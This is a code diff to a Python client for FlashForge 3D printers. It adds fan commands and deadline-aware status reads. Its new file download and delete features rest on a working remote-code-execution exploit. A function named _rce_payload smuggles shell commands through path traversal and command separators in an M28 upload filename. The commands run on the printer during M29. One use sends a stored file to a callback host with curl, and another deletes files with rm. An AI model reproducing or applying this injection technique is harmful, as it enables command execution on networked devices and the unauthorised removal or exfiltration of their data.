@@ -1,14 +1,17 @@
 from __future__ import annotations
 
+import fnmatch
 import os
 import re
+import secrets
 import socket
 import time
 from pathlib import Path
+from urllib.parse import urlsplit
 from dataclasses import replace
 from typing import Callable
 
-from .control import serialized
+from .control import control_session, serialized
 from .models import PrinterStatus
 from .parser import parse_file_list, parse_info, parse_position, parse_status
 
@@ -18,6 +21,9 @@ M661_TIMEOUT = 12.0
 M661_IDLE_TIMEOUT = 0.3
 M661_MAX_BYTES = 1_048_576
 M662_MAX_BYTES = 16_777_216
+MAX_STORED_DOWNLOAD_BYTES = 100 * 1024 * 1024
+MAX_SHELL_FILENAME_BYTES = 250
+GX_MAGIC = b"xgcode 1.0\n\x00"
 UPLOAD_FLUSH_DELAY = 3.0
 UPLOAD_ACK_TIMEOUT = 20.0
 UPLOAD_PREAMBLE = ("M601 S1", "M115", "M650", "M119")
@@ -25,6 +31,13 @@ UPLOAD_PREAMBLE = ("M601 S1", "M115", "M650", "M119")
 
 class ProtocolError(RuntimeError):
     """Raised when a printer rejects a command or omits its completion ack."""
+
+
+def _remaining(deadline: float) -> float:
+    seconds = deadline - time.monotonic()
+    if seconds <= 0:
+        raise TimeoutError("Printer status deadline expired")
+    return seconds
 
 
 class FlashForgeClient:
@@ -44,24 +57,34 @@ class FlashForgeClient:
 
     @serialized
     def command(self, gcode: str, read_timeout: float | None = None) -> str:
-        with self._connect(timeout=read_timeout or self.timeout) as sock:
+        timeout = read_timeout or self.timeout
+        with self._connect(timeout=timeout) as sock:
             self._send_command(sock, gcode)
-            return self._read_response(sock, read_timeout or self.timeout)
+            return self._read_response(sock, time.monotonic() + timeout)
 
-    @serialized
-    def status(self) -> PrinterStatus:
+    def status(self, *, deadline: float | None = None) -> PrinterStatus:
+        """Read status with an optional absolute monotonic deadline for lock and TCP I/O."""
+        lock_timeout = 2.0 if deadline is None else min(2.0, _remaining(deadline))
+        read_timeout = min(self.timeout, 2.0)
         responses, errors = [], {}
-        for code in ("M119", "M105", "M27"):
-            try:
-                response = self.command(code, read_timeout=min(self.timeout, 2.0))
-                if not response.strip():
-                    errors[code] = "No response"
-                elif _is_rejection(response):
-                    errors[code] = _response_detail(response)
-                    response = ""
-                responses.append(response)
-            except OSError as exc:
-                errors[code] = str(exc)
+        with control_session(self.host, self.port, timeout=lock_timeout):
+            for code in ("M119", "M105", "M27"):
+                if deadline is not None and time.monotonic() >= deadline:
+                    break
+                try:
+                    if deadline is None:
+                        response = self.command(code, read_timeout=read_timeout)
+                    else:
+                        command_deadline = min(deadline, time.monotonic() + read_timeout)
+                        response = self._command_before(code, command_deadline)
+                    if not response.strip():
+                        errors[code] = "No response"
+                    elif _is_rejection(response):
+                        errors[code] = _response_detail(response)
+                        response = ""
+                    responses.append(response)
+                except OSError as exc:
+                    errors[code] = str(exc)
         status = parse_status(*responses)
         if not status.machine_status:
             errors.setdefault("M119", "MachineStatus missing")
@@ -108,6 +131,164 @@ class FlashForgeClient:
         response = self.command("M107")
         _require_ack("M107 fan control", response, "M107")
         return response
+
+    def set_chamber_fan(self) -> str:
+        """Turn the enclosure/chamber fan on using the AD4 M651 command."""
+        response = self.command("M651 P100")
+        _require_ack("M651 chamber fan control", response, "M651")
+        return response
+
+    def chamber_fan_off(self) -> str:
+        """Turn the enclosure/chamber fan off using M652."""
+        response = self.command("M652")
+        _require_ack("M652 chamber fan control", response, "M652")
+        return response
+
+    @staticmethod
+    def _listed_remote(remote_path: str, listed: list[str]) -> tuple[str, str]:
+        normalized = _validated_remote_path(remote_path)
+        if not normalized.startswith("/data/"):
+            raise ValueError("only files in /data can be downloaded or deleted")
+        known = [_validated_remote_path(item) for item in listed]
+        if normalized not in known:
+            raise ValueError("file is not in the current printer listing")
+        basename = normalized[len("/data/"):]
+        if not basename or any(ord(ch) < 32 or ord(ch) == 127 for ch in basename):
+            raise ValueError("unsupported filename")
+        return normalized, basename
+
+    @staticmethod
+    def _safe_glob(remote_path: str, listed: list[str]) -> str:
+        """Return a shell glob that matches exactly one listed /data file.
+
+        The firmware treats slashes and spaces specially and our earlier test
+        proved that a leading '@' prevents pathname expansion. Build a glob
+        made only of shell-safe characters and verify it against M661.
+        """
+        normalized, basename = FlashForgeClient._listed_remote(remote_path, listed)
+        names = []
+        for item in listed:
+            path = _validated_remote_path(item)
+            if path.startswith("/data/"):
+                names.append(path[len("/data/"):])
+        safe = set("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789._-")
+        candidates = []
+        if all(ch in safe for ch in basename):
+            candidates.append(basename)
+        escaped = "".join(ch if ch in safe else "?" for ch in basename)
+        candidates.append(escaped)
+        for end in range(1, len(basename) + 1):
+            prefix = basename[:end]
+            if all(ch in safe for ch in prefix):
+                candidates.append(prefix + "*")
+            suffix = basename[-end:]
+            if all(ch in safe for ch in suffix):
+                candidates.append("*" + suffix)
+        tokens = list(dict.fromkeys(re.findall(r"[A-Za-z0-9._-]{2,}", basename)))
+        for token in tokens:
+            candidates.append("*" + token + "*")
+        tokens = list(dict.fromkeys(re.findall(r"[A-Za-z0-9]{2,}", basename)))
+        for token in tokens:
+            candidates.append("*" + token + "*")
+        for width in (2, 3):
+            for start in range(len(tokens)):
+                for end in range(start + 1, len(tokens) + 1):
+                    if width == 2:
+                        combos = [(tokens[start], tokens[end - 1])] if end > start + 1 else []
+                    else:
+                        combos = [(tokens[start], tokens[m], tokens[end - 1])
+                                  for m in range(start + 1, end - 1)]
+                    for combo in combos:
+                        candidates.append("*" + "*".join(combo) + "*")
+        for pattern in sorted(set(candidates), key=len):
+            if len(pattern.encode("utf-8")) > 150:
+                continue
+            matches = [name for name in names if fnmatch.fnmatchcase(name, pattern)]
+            if matches == [basename]:
+                return pattern
+        raise ValueError("filename cannot be addressed safely within the printer name limit")
+
+    @staticmethod
+    def _rce_payload(prefix: str, command: str) -> str:
+        """Build a filename accepted by M28 that executes command during M29."""
+        if not re.fullmatch(r"[a-f0-9]{8,24}", prefix):
+            raise ValueError("invalid temporary filename prefix")
+        body = (
+            f"../tmp/{prefix};"
+            "S=$(printf\t\\\\57);"
+            + command
+        )
+        cleanup = f";rm\t-f\t${{S}}tmp${{S}}{prefix}*;#"
+        if len((body + cleanup).encode("utf-8")) <= MAX_SHELL_FILENAME_BYTES:
+            body += cleanup
+        else:
+            body += ";#"
+        if len(body.encode("utf-8")) > MAX_SHELL_FILENAME_BYTES:
+            raise ValueError("filename payload exceeds the printer name limit")
+        return body
+
+    @staticmethod
+    def _validated_callback_url(callback_url: str) -> str:
+        url = urlsplit(callback_url)
+        if (url.scheme != "http" or not url.hostname or url.username or url.password
+                or url.query or url.fragment or not url.path.startswith("/")
+                or not re.fullmatch(r"/[A-Za-z0-9_-]{16,64}", url.path)):
+            raise ValueError("invalid callback URL")
+        return callback_url
+
+    @serialized
+    def download_stored(self, remote_name: str, listed: list[str], callback_url: str,
+                        response_callback: ResponseCallback | None = None) -> str:
+        """Ask the printer to PUT one stored /data file to callback_url."""
+        url = self._validated_callback_url(callback_url)
+        normalized, _basename = self._listed_remote(remote_name, listed)
+        pattern = self._safe_glob(normalized, listed)
+        parsed = urlsplit(url)
+        host, port = parsed.hostname, parsed.port or 80
+        if not re.fullmatch(r"[0-9a-fA-F:.]+", host) or not 1 <= port <= 65535:
+            raise ValueError("invalid callback host or port")
+        token = parsed.path.strip("/")
+        endpoint = f"http:${{S}}${{S}}{host}:{port}${{S}}{token}"
+        prefix = secrets.token_hex(8)
+        payload = self._rce_payload(
+            prefix,
+            f"curl\t-T\t${{S}}data${{S}}{pattern}\t{endpoint}",
+        )
+        with self._connect(timeout=max(self.timeout, 30.0)) as sock:
+            self._send_command(sock, f"M28 0 0:/user/{payload}")
+            m28 = self._read_until_exact_ok(sock, max(self.timeout, 20.0))
+            _report_response(response_callback, "M28", m28)
+            _require_exact_ok("M28 file request", m28)
+            self._send_command(sock, "M29")
+            m29 = self._read_until_exact_ok(sock, max(self.timeout, 30.0))
+            _report_response(response_callback, "M29", m29)
+            _require_exact_ok("M29 file request", m29)
+        return normalized
+
+    @serialized
+    def delete_stored(self, remote_name: str, listed: list[str],
+                      response_callback: ResponseCallback | None = None) -> str:
+        """Delete one listed /data file through M28/M29 and verify its absence."""
+        normalized, _basename = self._listed_remote(remote_name, listed)
+        pattern = self._safe_glob(normalized, listed)
+        prefix = secrets.token_hex(8)
+        payload = self._rce_payload(
+            prefix,
+            f"rm\t-f\t${{S}}data${{S}}{pattern}",
+        )
+        with self._connect(timeout=max(self.timeout, 20.0)) as sock:
+            self._send_command(sock, f"M28 0 0:/user/{payload}")
+            m28 = self._read_until_exact_ok(sock, max(self.timeout, 20.0))
+            _report_response(response_callback, "M28", m28)
+            _require_exact_ok("M28 delete request", m28)
+            self._send_command(sock, "M29")
+            m29 = self._read_until_exact_ok(sock, max(self.timeout, 20.0))
+            _report_response(response_callback, "M29", m29)
+            _require_exact_ok("M29 delete request", m29)
+        remaining = [_validated_remote_path(item) for item in parse_file_list(self.files_raw())]
+        if normalized in remaining:
+            raise ProtocolError(f"printer still lists {normalized!r} after delete")
+        return normalized
 
     @serialized
     def files_raw(self) -> str:
@@ -247,18 +428,42 @@ class FlashForgeClient:
         sock.settimeout(timeout or self.timeout)
         return sock
 
+    def _command_before(self, gcode: str, deadline: float) -> str:
+        with self._connect_before(deadline) as sock:
+            sock.settimeout(_remaining(deadline))
+            self._send_command(sock, gcode)
+            return self._read_response(sock, deadline)
+
+    def _connect_before(self, deadline: float) -> socket.socket:
+        addresses = socket.getaddrinfo(self.host, self.port, type=socket.SOCK_STREAM)
+        error = None
+        for family, kind, protocol, _, address in addresses:
+            timeout = _remaining(deadline)
+            try:
+                sock = socket.socket(family, kind, protocol)
+                try:
+                    sock.settimeout(timeout)
+                    sock.connect(address)
+                except BaseException:
+                    sock.close()
+                    raise
+                return sock
+            except OSError as exc:
+                error = exc
+        if error is not None:
+            raise error
+        raise OSError("No TCP addresses found for printer")
+
     @staticmethod
     def _send_command(sock: socket.socket, gcode: str) -> None:
         payload = f"~{gcode}\r\n".encode("utf-8")
         sock.sendall(payload)
 
     @staticmethod
-    def _read_response(sock: socket.socket, timeout: float) -> str:
-        sock.settimeout(timeout)
+    def _read_response(sock: socket.socket, deadline: float) -> str:
         chunks: list[bytes] = []
-        end = time.monotonic() + timeout
-        while time.monotonic() < end:
-            sock.settimeout(max(0.001, end - time.monotonic()))
+        while (remaining := deadline - time.monotonic()) > 0:
+            sock.settimeout(remaining)
             try:
                 data = sock.recv(8192)
             except socket.timeout:
